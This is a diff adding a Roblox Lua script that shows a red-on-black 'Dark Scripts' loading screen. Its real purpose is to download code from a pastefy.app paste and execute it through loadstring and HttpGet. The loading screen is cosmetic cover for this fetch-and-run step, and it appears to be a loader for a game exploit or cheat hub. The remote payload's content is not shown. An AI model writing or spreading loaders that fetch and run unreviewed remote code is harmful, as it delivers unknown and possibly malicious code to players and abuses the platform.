@@ -1,0 +1,63 @@
+-- Create the loading screen GUI
+local player = game:GetService("Players").LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+local loadingGui = Instance.new("ScreenGui")
+loadingGui.Name = "LoadingScreen"
+loadingGui.Parent = playerGui
+
+-- Main frame
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 300, 0, 150)
+frame.Position = UDim2.new(0.5, -150, 0.5, -75)
+frame.BackgroundColor3 = Color3.fromRGB(10, 10, 10) -- Dark background
+frame.BorderSizePixel = 0
+frame.Parent = loadingGui
+
+-- Title text
+local title = Instance.new("TextLabel")
+title.Name = "Title"
+title.Size = UDim2.new(0.8, 0, 0.4, 0)
+title.Position = UDim2.new(0.1, 0, 0.3, 0)
+title.BackgroundTransparency = 1
+title.Text = "Dark Scripts"
+title.TextColor3 = Color3.fromRGB(255, 0, 0) -- Red glowing text
+title.Font = Enum.Font.GothamBold
+title.TextSize = 24
+title.TextScaled = true
+title.Parent = frame
+
+-- Loading animation function
+local function showLoadingAnimation()
+    local TweenService = game:GetService("TweenService")
+    
+    -- Fade in effect
+    local tweenIn = TweenService:Create(title, TweenInfo.new(1), {TextTransparency = 0})
+    local tweenOut = TweenService:Create(title, TweenInfo.new(1), {TextTransparency = 1})
+    
+    title.TextTransparency = 1
+    tweenIn:Play()
+    tweenIn.Completed:Wait()
+    
+    -- Load the external script while showing loading screen
+    local loadSuccess, loadError = pcall(function()
+        loadstring(game:HttpGet("https://pastefy.app/vwB91OLj/raw", true))()
+    end)
+    
+    -- Hold for 2 seconds (minimum display time)
+    task.wait(2)
+    
+    -- Fade out
+    tweenOut:Play()
+    tweenOut.Completed:Wait()
+    
+    -- Remove loading screen
+    loadingGui:Destroy()
+    
+    if not loadSuccess then
+        warn("Script load error:", loadError)
+    end
+end
+
+-- Start the loading animation and script loading
+showLoadingAnimation()
